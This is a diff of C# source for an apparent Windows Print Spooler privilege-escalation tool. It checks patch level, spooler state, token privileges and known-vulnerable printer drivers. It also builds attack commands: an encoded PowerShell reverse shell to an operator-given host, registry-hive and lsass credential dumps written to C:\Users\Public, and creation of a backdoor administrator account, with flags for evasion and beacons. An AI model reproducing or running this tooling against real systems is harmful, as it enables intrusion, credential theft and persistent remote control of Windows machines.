+        public Row(string i, string p, string c, string v, string e) { Id=i; Primitive=p; Cve=c; Verdict=v; Evidence=e; } }
+
+    static Row ClassifyPatch(string id, string prim, string cve, string build, int tb, int tu, bool spooler)
+    {
+        int maj, ubr;
+        if (!TryParseBuild(build, out maj, out ubr))
+            return new Row(id, prim, cve, "unknown", "could not parse build " + build);
+        bool patched = tb == 0 || (maj > tb) || (maj == tb && ubr >= tu);
+        if (!patched)
+            return new Row(id, prim, cve, spooler ? "VULNERABLE (patch missing)" : "VULNERABLE-not-exploitable (spooler stopped)",
+                $"build {build} < {tb}.{tu}");
+        return new Row(id, prim, cve, "not-vulnerable", $"build {build} >= {tb}.{tu}");
+    }
+
+    static Row Override(Row r, string verdict, string evidence) { r.Verdict = verdict; r.Evidence = evidence; return r; }
+
+    // Map a (vulnerable, spooler-running) pair to the 4-tier verdict.
+    static string Tier(bool vulnerable, bool spoolerRunning, string note)
+    {
+        if (!vulnerable) return "not-vulnerable";
+        if (!spoolerRunning) return "vulnerable-not-exploitable (spooler stopped)";
+        return "EXPLOITABLE" + (note.Length > 0 ? " (" + note + ")" : "");
+    }
+
+    static void PrintTable(List<Row> rows)
+    {
+        Say("=== Classification ===");
+        Say($"{"ID",-3} {"Primitive",-28} {"CVE",-16} {"Verdict",-36} Evidence");
+        foreach (var r in rows)
+            Say($"{r.Id,-3} {r.Primitive,-28} {r.Cve,-16} {r.Verdict,-36} {r.Evidence}");
+        Say("");
+        Say("Tiers: not-vulnerable / vulnerable-not-exploitable / exploitable / confirmed");
+    }
+
+    static string GetBuild()
+    {
+        int major = 0, ubr = 0;
+        object b = Registry.GetValue(@"HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion", "CurrentBuildNumber", null);
+        object u = Registry.GetValue(@"HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion", "UBR", null);
+        if (b != null) int.TryParse(b.ToString(), out major);
+        if (u != null) int.TryParse(u.ToString(), out ubr);
+        return major + "." + ubr;
+    }
+
+    static bool TryParseBuild(string build, out int major, out int ubr)
+    {
+        major = 0; ubr = 0;
+        var parts = build.Split(new char[] { '.' });
+        return parts.Length >= 1 && int.TryParse(parts[0], out major) &&
+               (parts.Length < 2 || int.TryParse(parts[1], out ubr));
+    }
+
+    static bool IsSpoolerRunning()
+    {
+        try { using (var sc = new ServiceController("Spooler")) return sc.Status == ServiceControllerStatus.Running; }
+        catch { return false; }
+    }
+
+    static int? GetDword(string path, string name)
+    {
+        object v = Registry.GetValue(@"HKEY_LOCAL_MACHINE\" + path, name, null);
+        if (v == null) return null;
+        int i; return int.TryParse(v.ToString(), out i) ? i : (int?)null;
+    }
+
+    // Known-vulnerable signed printer drivers used in BYOVD / Concealed Position chains.
+    static readonly string[] VULN_DRIVERS = {
+        "Lexmark Universal v2",   // ACIDDAMAGE / CVE-2021-35449
+    };
+
+    static List<string> GetPrinterDrivers()
+    {
+        var names = new List<string>();
+        try
+        {
+            foreach (var ver in new[] { "Version-3", "Version-4" })
+            {
+                using (var key = Registry.LocalMachine.OpenSubKey(
+                    @"SYSTEM\CurrentControlSet\Control\Print\Environments\Windows x64\Drivers\" + ver))
+                {
+                    if (key != null)
+                        foreach (var n in key.GetSubKeyNames())
+                            names.Add(n);
+                }
+            }
+        }
+        catch { }
+        return names;
+    }
+
+    static bool HasVulnerableDriver(List<string> drivers)
+    {
+        foreach (var d in drivers)
+            foreach (var v in VULN_DRIVERS)
+                if (d.IndexOf(v, StringComparison.OrdinalIgnoreCase) >= 0)
+                    return true;
+        return false;
+    }
+
+    // The path of an already-installed printer driver's main DLL (needed as a
+    // valid pDriverPath when adding a new driver). Reads the spooler registry.
+    static string GetExistingDriverPath()
+    {
+        const string dir = @"C:\Windows\System32\spool\drivers\x64\3\";
+        try
+        {
+            using (var key = Registry.LocalMachine.OpenSubKey(
+                @"SYSTEM\CurrentControlSet\Control\Print\Environments\Windows x64\Drivers\Version-3"))
+            {
+                if (key == null) return null;
+                foreach (var name in key.GetSubKeyNames())
+                {
+                    using (var dk = key.OpenSubKey(name))
+                    {
+                        var driver = dk.GetValue("Driver") as string;
+                        if (!string.IsNullOrEmpty(driver))
+                        {
+                            string full = dir + driver;
+                            if (File.Exists(full)) return full;
+                            // maybe a versioned subdir
+                            foreach (var sub in Directory.GetDirectories(dir))
+                            {
+                                string alt = Path.Combine(sub, driver);
+                                if (File.Exists(alt)) return alt;
+                            }
+                        }
+                    }
+                }
+            }
+        }
+        catch { }
+        return null;
+    }
+
+    static string Fmt(int? v) => v.HasValue ? v.Value.ToString() : "(absent)";
+
+    // =====================================================================
+    // Context / privilege awareness
+    // =====================================================================
+
+    [DllImport("advapi32.dll", SetLastError = true)]
+    static extern bool OpenProcessToken(IntPtr h, uint access, out IntPtr tok);
+    [DllImport("advapi32.dll", SetLastError = true)]
+    static extern bool GetTokenInformation(IntPtr tok, int cls, IntPtr info, uint len, out uint ret);
+    [DllImport("advapi32.dll", SetLastError = true, CharSet = CharSet.Unicode)]
+    static extern bool LookupPrivilegeName(string sys, ref long luid, System.Text.StringBuilder name, ref uint len);
+    [DllImport("kernel32.dll")]
+    static extern IntPtr GetCurrentProcess();
+    [DllImport("kernel32.dll")]
+    static extern bool CloseHandle(IntPtr h);
+
+    const int TokenPrivileges = 3;
+    const uint TOKEN_QUERY = 0x0008;
+    const uint SE_PRIVILEGE_ENABLED = 0x00000002;
+
+    static Dictionary<string, bool> GetPrivileges()
+    {
+        var res = new Dictionary<string, bool>();
+        IntPtr tok;
+        if (!OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, out tok)) return res;
+        try
+        {
+            uint need;
+            GetTokenInformation(tok, TokenPrivileges, IntPtr.Zero, 0, out need);
+            if (need == 0) return res;
+            IntPtr buf = Marshal.AllocHGlobal((int)need);
+            try
+            {
+                if (!GetTokenInformation(tok, TokenPrivileges, buf, need, out need)) return res;
+                uint count = (uint)Marshal.ReadInt32(buf);
+                IntPtr p = IntPtr.Add(buf, 4);
+                for (uint i = 0; i < count; i++)
+                {
+                    long luid = Marshal.ReadInt64(p);
+                    uint attrs = (uint)Marshal.ReadInt32(IntPtr.Add(p, 8));
+                    var sb = new System.Text.StringBuilder(128);
+                    uint nl = (uint)sb.Capacity;
+                    if (LookupPrivilegeName(null, ref luid, sb, ref nl))
+                        res[sb.ToString()] = (attrs & SE_PRIVILEGE_ENABLED) != 0;
+                    p = IntPtr.Add(p, 12);
+                }
+            }
+            finally { Marshal.FreeHGlobal(buf); }
+        }
+        catch { }
+        finally { CloseHandle(tok); }
+        return res;
+    }
+
+    static bool IsAdmin()
+    {
+        try
+        {
+            var id = System.Security.Principal.WindowsIdentity.GetCurrent();
+            var p = new System.Security.Principal.WindowsPrincipal(id);
+            return p.IsInRole(System.Security.Principal.WindowsBuiltInRole.Administrator);
+        }
+        catch { return false; }
+    }
+
+    static string Whoami()
+    {
+        try { return System.Security.Principal.WindowsIdentity.GetCurrent().Name; }
+        catch { return "?"; }
+    }
+
+    static bool IsSystem()
+    {
+        return Whoami().IndexOf("system", StringComparison.OrdinalIgnoreCase) >= 0 &&
+               Whoami().IndexOf("nt authority", StringComparison.OrdinalIgnoreCase) >= 0;
+    }
+
+    // Report the current token and return true if we are already SYSTEM (no LPE needed).
+    static bool ReportContext()
+    {
+        Say("=== Context ===");
+        Say($"  User        : {Whoami()}");
+        Say($"  Administrator: {(IsAdmin() ? "yes" : "no")}");
+        var privs = GetPrivileges();
+        foreach (var name in new[] { "SeImpersonatePrivilege", "SeDebugPrivilege", "SeLoadDriverPrivilege", "SeTcbPrivilege", "SeAssignPrimaryTokenPrivilege" })
+            if (privs.ContainsKey(name))
+                Say($"  {name,-28}: {(privs[name] ? "Enabled" : "Disabled")}");
+        if (IsAdmin() && !IsSystem())
+            Say("  note: running as admin — Point&Print restrictions (A2/B1) do not bind this context; driver install is permitted regardless.");
+        Say("");
+        return IsSystem();
+    }
+
+    // =====================================================================
+    // Command builders (Tier 2 convenience wrappers around --command)
+    // =====================================================================
+
+    static string PsEnc(string script)
+    {
+        return Convert.ToBase64String(System.Text.Encoding.Unicode.GetBytes(script));
+    }
+
+    static string ReverseShellCommand(string host, int port)
+    {
+        string ps = "$c=New-Object Net.Sockets.TCPClient('" + host + "'," + port + ");" +
+                    "$s=$c.GetStream();[byte[]]$b=0..65535|%{0};" +
+                    "while(($i=$s.Read($b,0,$b.Length)) -ne 0){" +
+                    "$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);" +
+                    "$r=(iex $d 2>&1|Out-String);$x=$r+'PS '+(pwd).Path+'> ';" +
+                    "$y=([text.encoding]::ASCII).GetBytes($x);$s.Write($y,0,$y.Length)}";
+        return "powershell -nop -enc " + PsEnc(ps);
+    }
+
+    static string DumpCredsCommand()
+    {
+        // reg save SAM/SYSTEM/SECURITY for offline parsing (no lsass touching).
+        return "reg save HKLM\\SAM C:\\Users\\Public\\~sam.save /y & " +
+               "reg save HKLM\\SYSTEM C:\\Users\\Public\\~sys.save /y & " +
+               "reg save HKLM\\SECURITY C:\\Users\\Public\\~sec.save /y";
+    }
+
+    static string DumpLsassCommand()
+    {
+        // MiniDump lsass via comsvcs.dll (needs the full token's SeDebugPrivilege).
+        // base64 so no quote-escaping fights with the cmd.exe /c wrapper.
+        string ps = "$p=(Get-Process lsass).Id;" +
+                    "rundll32 C:\\Windows\\System32\\comsvcs.dll MiniDump $p C:\\Users\\Public\\~lsass.dmp full";
+        return "powershell -nop -enc " + PsEnc(ps);
+    }
+
+    static string AddUserCommand(string userPass)
+    {
+        var p = userPass.Split(new char[] { ':' }, 2);
+        string u = p[0], pw = p.Length > 1 ? p[1] : "P@ssw0rd!";
+        return "net user " + u + " \"" + pw + "\" /add & net localgroup Administrators " + u + " /add";
+    }
+
+    // =====================================================================
+    // Args
+    // =====================================================================
+
+    class Opts
+    {
+        public bool Help, Confirm, Machine, Cleanup, DumpCreds, DumpLsass, Quiet, ContinueOnFail, Evasion;
+        public string Exploit;   // null = none, "classic", "all", "gdl", "spoolfool"
+        public string Command = "whoami /all";
+        public string Shell;     // "ip:port" or null
+        public string Beacon;    // path or null
+        public string AddUser;   // "user:pass" or null
+        public string Scan;      // CIDR for remote detection (null = none)
+    }
+
+    static Opts ParseArgs(string[] a)
+    {
+        var o = new Opts();
+        for (int i = 0; i < a.Length; i++)
+        {
+            switch (a[i])
+            {
+                case "-h": case "--help": o.Help = true; break;
+                case "--confirm-exploit": o.Confirm = true; break;
+                case "--machine": o.Machine = true; break;
+                case "--cleanup": o.Cleanup = true; break;
+                case "--dump-creds": o.DumpCreds = true; break;
+                case "--dump-lsass": o.DumpLsass = true; break;
+                case "--quiet": o.Quiet = true; break;
+                case "--continue-on-fail": o.ContinueOnFail = true; break;
+                case "--evasion": o.Evasion = true; break;
+                case "--shell":
+                    if (i + 1 < a.Length) o.Shell = a[++i];
+                    break;
+                case "--beacon":
+                    if (i + 1 < a.Length) o.Beacon = a[++i];
+                    break;
+                case "--add-user":
+                    if (i + 1 < a.Length) o.AddUser = a[++i];
+                    break;
+                case "--scan":
+                    if (i + 1 < a.Length) o.Scan = a[++i];
+                    break;
+                case "--exploit":
+                    if (i + 1 < a.Length) o.Exploit = a[++i];
+                    break;
+                case "--command":
+                    if (i + 1 < a.Length) o.Command = a[++i];
+                    break;
+            }
+        }
+        // convenience flags override the command
+        if (o.Shell != null)
+        {
+            var hp = o.Shell.Split(new char[] { ':' }, 2);
+            int port;
+            int.TryParse(hp.Length > 1 ? hp[1] : "4444", out port);
+            o.Command = ReverseShellCommand(hp[0], port);
+        }
+        else if (o.Beacon != null)
+            o.Command = o.Beacon;
+        else if (o.DumpCreds)
+            o.Command = DumpCredsCommand();
+        else if (o.DumpLsass)
+            o.Command = DumpLsassCommand();
+        else if (o.AddUser != null)
+            o.Command = AddUserCommand(o.AddUser);
+        return o;
+    }
+}
